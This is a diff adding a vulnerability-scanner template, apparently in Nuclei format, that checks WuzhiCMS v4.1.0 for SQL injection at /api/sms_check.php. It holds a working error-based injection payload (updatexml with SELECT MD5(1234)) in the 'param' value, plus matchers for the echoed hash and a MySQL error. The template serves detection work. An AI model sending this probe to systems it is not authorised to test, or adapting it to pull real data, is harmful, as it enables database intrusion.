@@ -1,0 +1,26 @@
+id: wuzhicms-v410-sqli
+info:
+    name: wuzhicms-v410-sqli
+    author: xlens
+    severity: high
+    reference:
+        - https://github.com/wuzhicms/wuzhicms/issues/184
+    tags: xlens-seed,wuzhicms-v410-sqli
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/api/sms_check.php?param=1%27%20and%20updatexml(1,concat(0x7e,(SELECT%20MD5(1234)),0x7e),1)--%20'
+      matchers-condition: and
+      matchers:
+        - type: status
+          status:
+            - 200
+        - type: word
+          part: body
+          words:
+            - 81dc9bdb52d04dc20036dbd8313ed05
+        - type: word
+          part: body
+          words:
+            - sql_error:MySQL Query Error
